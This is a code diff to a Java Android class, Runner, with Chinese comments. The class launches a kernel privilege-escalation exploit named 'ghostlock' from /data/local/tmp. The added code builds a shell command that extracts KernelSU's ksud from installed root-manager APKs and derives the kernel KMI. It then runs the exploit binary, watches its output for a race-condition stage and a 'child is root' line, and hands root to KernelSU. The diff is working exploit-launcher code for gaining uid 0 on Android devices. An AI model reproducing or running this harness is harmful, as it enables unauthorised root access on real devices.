@@ -33,8 +33,11 @@ public final class Runner {
         void onPhase(String text);
     }
 
-    public static final String BIN = "/data/local/tmp/ghostlock-dev";
-    public static final String PROFILE = "/data/local/tmp/profile.bin";
+    /** 工作目录：page-free（Sesame）路线的二进制 + transport + anchor 状态都在这里。 */
+    public static final String DIR = "/data/local/tmp/ghostroot";
+    public static final String BIN = DIR + "/ghostlock.so";
+    public static final String TRANSPORT = DIR + "/transport.json";
+    public static final String WORK = DIR + "/work";
     private static final String SH = "/system/bin/sh";
 
     private static final long RUN_TIMEOUT_MS = 125_000L;
@@ -122,8 +125,9 @@ public final class Runner {
     }
 
     public static boolean pushAssets(Context ctx, Listener l) {
-        return pushAsset(ctx, "ghostlock-dev", BIN, true, l)
-                && pushAsset(ctx, "profile.bin", PROFILE, false, l);
+        runForOutput("/system/bin/mkdir -p " + WORK, 5000);
+        return pushAsset(ctx, "ghostlock.so", BIN, true, l)
+                && pushAsset(ctx, "transport.json", TRANSPORT, false, l);
     }
 
     /**
@@ -210,6 +214,42 @@ public final class Runner {
         }
     }
 
+    /**
+     * 在一次 shell 里：清 anchor 状态 → 找 KernelSU 的 ksud（从已装管理器的 APK 里解出
+     * libksud.so）→ 从 uname -r 推 KMI → exec 随包的 ghostlock.so（page-free select_stack）。
+     * 环境变量/参数与 Sesame 的 execute.sh 一致（实测路径），全部用绝对路径避免锁屏 PATH 坑。
+     */
+    private static String runCommand(boolean hasTimeout) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("PATH=/product/bin:/system/bin:/system_ext/bin:/vendor/bin:/system/xbin; export PATH; ");
+        sb.append("D=").append(DIR).append("; W=").append(WORK).append("; ");
+        sb.append("/system/bin/rm -f $W/.ghostlock_anchor $W/.execute_rc; ");
+        sb.append("KSUD=$W/ksud; PKG=; ");
+        sb.append("if [ ! -x $KSUD ]; then ");
+        sb.append("for pkg in me.weishu.kernelsu com.resukisu.resukisu org.bakasu.bakasu com.rifsxd.ksunext me.weishu.kernelsu.pr com.sukisu.ultra com.kowx712.supermanager; do ");
+        sb.append("apk=$(/system/bin/cmd package path \"$pkg\" 2>/dev/null | /system/bin/head -n 1); apk=${apk#package:}; ");
+        sb.append("[ -n \"$apk\" ] && [ -f \"$apk\" ] || continue; ");
+        sb.append("if /system/bin/unzip -l \"$apk\" 2>/dev/null | /system/bin/grep -q 'lib/arm64-v8a/libksud.so'; then ");
+        sb.append("/system/bin/unzip -p \"$apk\" lib/arm64-v8a/libksud.so > \"$KSUD\" 2>/dev/null && [ -s \"$KSUD\" ] && /system/bin/chmod 755 \"$KSUD\" && PKG=$pkg && break; ");
+        sb.append("fi; done; ");
+        sb.append("else ");
+        sb.append("for pkg in me.weishu.kernelsu com.resukisu.resukisu org.bakasu.bakasu com.rifsxd.ksunext me.weishu.kernelsu.pr com.sukisu.ultra com.kowx712.supermanager; do ");
+        sb.append("if /system/bin/cmd package list packages 2>/dev/null | /system/bin/grep -qx \"package:$pkg\"; then PKG=$pkg; break; fi; done; ");
+        sb.append("fi; ");
+        sb.append("[ -n \"$PKG\" ] || PKG=me.weishu.kernelsu; ");
+        sb.append("REL=$(/system/bin/uname -r); ");
+        sb.append("K=$(/system/bin/printf '%s' \"$REL\" | /system/bin/sed -n 's/^\\([0-9][0-9]*\\.[0-9][0-9]*\\).*/\\1/p'); ");
+        sb.append("A=$(/system/bin/printf '%s' \"$REL\" | /system/bin/sed -n 's/.*\\(android[0-9][0-9]*\\).*/\\1/p'); ");
+        sb.append("KMI=\"$A-$K\"; ");
+        sb.append("T=''; ");
+        sb.append("[ -x \"$KSUD\" ] && [ -n \"$A\" ] && [ -n \"$K\" ] && T=\"ksu|$PKG|$KSUD|$KMI\"; ");
+        sb.append("exec env GHOSTLOCK_HOME=$W TMPDIR=$W HOME=$W GHOSTLOCK_KSU_LOG=$W/.ghostlock_ksu.log ");
+        sb.append("GHOSTLOCK_HANDOFF_TARGETS=\"$T\" GHOSTLOCK_ANCHOR_TRUSTED=1 ");
+        if (hasTimeout) sb.append("/system/bin/timeout 115 ");
+        sb.append("$D/ghostlock.so --load-prebuilt-profile $D/transport.json --dump-kernel-log $W/debug 2>&1");
+        return sb.toString();
+    }
+
     /** 跑一次 exploit。 */
     public static Result attempt(Listener l) {
         lastFailure = "";
@@ -227,9 +267,8 @@ public final class Runner {
         try {
             // 有的 ROM/环境没有 timeout 命令；没有就自己管超时（下面 deadline 会 kill）
             boolean hasTimeout = !runForOutput("/system/bin/ls /system/bin/timeout 2>/dev/null", 3000).isEmpty();
-            String prefix = hasTimeout ? "/system/bin/timeout 115 " : "";
             if (!hasTimeout) l.onLog("[app] 设备上没有 /system/bin/timeout，改由 App 侧计时");
-            p = sh(prefix + BIN + " --load-prebuilt-profile " + PROFILE + " 2>&1");
+            p = sh(runCommand(hasTimeout));
         } catch (Throwable t) {
             lastFailure = "启动 exploit 失败: " + t;
             l.onLog("[app] " + lastFailure);
@@ -248,6 +287,7 @@ public final class Runner {
 
         boolean rootedSeen = false;
         boolean ksuSeen = false;
+        boolean handoffFailed = false;
         boolean reachedRace = false;
         long deadline = System.currentTimeMillis() + RUN_TIMEOUT_MS;
         long ksuDeadline = 0;
@@ -262,17 +302,28 @@ public final class Runner {
             if (line != null) {
                 l.onLog(line);
                 if (line.contains("child is root")) rootedSeen = true;
-                if (line.contains("KernelSU ready") || line.contains("KernelSU module loaded")) ksuSeen = true;
+                if (line.contains("KernelSU ready") || line.contains("KernelSU module loaded")
+                        || line.contains("HANDOFF-SUMMARY handoff=ok")) ksuSeen = true;
                 if (line.contains("pselect pre-select")) reachedRace = true;
                 if (rootedSeen && ksuDeadline == 0) ksuDeadline = now + KSU_WAIT_MS;
+                if (line.contains("HANDOFF-SUMMARY") && !line.contains("handoff=ok")) handoffFailed = true;
+                if (line.contains("the root manager did not become ready")) handoffFailed = true;
                 if (rootedSeen && ksuSeen) {
                     destroy(p);
                     return Result.ROOTED;
                 }
             }
             if (rootedSeen && ksuDeadline > 0 && now > ksuDeadline) {
+                if (Status.rootAliveNow()) {
+                    destroy(p);
+                    return Result.ROOTED;
+                }
                 destroy(p);
-                return Result.ROOTED;   // 拿到 uid 0 就算成功
+                killLeftovers();
+                lastFailure = handoffFailed
+                        ? "拿到 uid 0 但 KernelSU handoff 失败（ksud 没找到/没加载）"
+                        : "拿到 uid 0 但 KernelSU 没在 " + (KSU_WAIT_MS / 1000) + " 秒内就绪";
+                return Result.NEED_REBOOT;
             }
             if (now > deadline) {
                 l.onPhase("超时，清理进程");
@@ -293,12 +344,22 @@ public final class Runner {
         while ((line2 = lines.poll()) != null) {
             l.onLog(line2);
             if (line2.contains("child is root")) rootedSeen = true;
-            if (line2.contains("KernelSU ready") || line2.contains("KernelSU module loaded")) ksuSeen = true;
+            if (line2.contains("KernelSU ready") || line2.contains("KernelSU module loaded")
+                    || line2.contains("HANDOFF-SUMMARY handoff=ok")) ksuSeen = true;
             if (line2.contains("pselect pre-select")) reachedRace = true;
+            if (line2.contains("HANDOFF-SUMMARY") && !line2.contains("handoff=ok")) handoffFailed = true;
+            if (line2.contains("the root manager did not become ready")) handoffFailed = true;
         }
-        if (rootedSeen || Status.rootAliveNow()) {
-            killLeftovers();
+        if (ksuSeen || Status.rootAliveNow()) {
+            // 成功时绝不能 pkill：驻留的 root worker 被杀会连带毁掉已提权的进程
             return Result.ROOTED;
+        }
+        if (rootedSeen || handoffFailed) {
+            killLeftovers();
+            lastFailure = handoffFailed
+                    ? "KernelSU handoff 失败（ksud 没找到/没加载）"
+                    : "拿到 uid 0 但 KernelSU 没起来";
+            return Result.NEED_REBOOT;
         }
         lastFailure = reachedRace ? "进入竞态但没写成（PI 路由失败）" : "没走到竞态就失败了（看日志尾部）";
         killLeftovers();
@@ -322,7 +383,7 @@ public final class Runner {
 
     public static void killLeftovers() {
         try {
-            IRemoteProcess p = sh("/system/bin/pkill -f ghostlock-dev");
+            IRemoteProcess p = sh("/system/bin/pkill -f /data/local/tmp/ghostroot");
             p.waitFor();
             p.destroy();
         } catch (Throwable ignored) {
